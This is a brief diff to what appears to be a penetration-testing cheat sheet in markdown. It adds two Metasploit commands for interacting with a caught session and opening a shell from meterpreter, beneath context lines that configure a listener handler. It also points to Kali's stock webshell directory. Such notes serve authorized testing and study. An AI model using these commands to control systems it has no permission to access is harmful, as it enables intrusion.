@@ -8,6 +8,8 @@
 > * msf (handler) > set LPORT 8443
 > * msf (handler) > set ExitOnSession false
 > * msf (handler) > exploit -j
+> * msf exploit(handler) > sessions -i 1
+> * meterpreter > shell
 
 ## Create web payloads
 * Common webshell in Kali: /usr/share/webshells
